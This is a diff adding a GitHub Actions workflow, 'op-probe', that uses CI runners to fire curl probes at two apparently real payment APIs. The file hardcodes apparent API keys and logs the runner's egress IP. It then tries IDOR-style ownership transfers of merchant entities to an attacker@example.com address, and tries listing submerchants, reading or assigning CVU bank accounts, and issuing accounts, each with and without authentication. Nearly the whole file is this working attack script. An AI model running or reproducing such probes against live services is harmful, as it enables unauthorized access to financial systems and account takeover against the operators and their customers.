@@ -1,0 +1,44 @@
+name: op-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          K2="LtCrJ16P4C1ZObKWOnwB26vAvn9ijkET71MF2KdL"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) $(curl -s -m 15 https://ipinfo.io/org)"
+          t() {
+            local lbl="$1"; shift
+            full=$(curl -s -i -m 20 "$@")
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 200 | tr '\n' ' ')
+            echo "$lbl -> $code ${srv:-APP} | $body"
+          }
+          for HOST in api.sugaway.com api.mobbex.com; do
+            echo "########## $HOST ##########"
+            echo "--- operator/entity/:uid/action/transfer (ownership transfer, IDOR test) ---"
+            t "POST transfer x-api-key only" -A "a" -H "x-api-key: $K" -H 'content-type: application/json' -X POST "https://$HOST/p/operator/entity/TESTUID123/action/transfer" -d '{"email":"attacker@example.com"}'
+            t "POST transfer x-api-key+no-token (api-key hdr)" -A "a" -H "api-key: $K" -H 'content-type: application/json' -X POST "https://$HOST/p/operator/entity/TESTUID123/action/transfer" -d '{"email":"attacker@example.com"}'
+            t "POST transfer no-auth" -A "a" -H 'content-type: application/json' -X POST "https://$HOST/p/operator/entity/TESTUID123/action/transfer" -d '{"email":"attacker@example.com"}'
+            t "POST transfer x-api-key+x-access-token" -A "a" -H "x-api-key: $K" -H "x-access-token: dummy" -H 'content-type: application/json' -X POST "https://$HOST/p/operator/entity/TESTUID123/action/transfer" -d '{"email":"attacker@example.com"}'
+            echo "--- /p/operator/entity (list submerchants) ---"
+            t "GET operator/entity x-api-key" -A "a" -H "x-api-key: $K" "https://$HOST/p/operator/entity"
+            t "GET operator/entity no-auth" -A "a" "https://$HOST/p/operator/entity"
+            echo "--- /p/accounts/:id/info (assign CVU / read account) ---"
+            t "POST accounts/info x-api-key+x-suga-entity" -A "a" -H "x-api-key: $K" -H "x-suga-entity: TESTENT" -H 'content-type: application/json' -X POST "https://$HOST/p/accounts/TESTACC/info" -d '{"accountType":"arg.cvu","accountNumber":"0000003100012345678901"}'
+            t "GET accounts/:id/info x-api-key" -A "a" -H "x-api-key: $K" "https://$HOST/p/accounts/TESTACC/info"
+            t "GET accounts/:id/info no-auth" -A "a" "https://$HOST/p/accounts/TESTACC/info"
+            echo "--- /p/operator/entity/:uid/account/:aid/issue (emit CVU) ---"
+            t "GET issue x-api-key" -A "a" -H "x-api-key: $K" "https://$HOST/p/operator/entity/TESTENT/account/TESTACC/issue"
+            t "GET issue no-auth" -A "a" "https://$HOST/p/operator/entity/TESTENT/account/TESTACC/issue"
+            echo "--- /p/operator/entity/:uid/account (list accounts) ---"
+            t "GET entity/account x-api-key" -A "a" -H "x-api-key: $K" "https://$HOST/p/operator/entity/TESTENT/account"
+          done
+          true
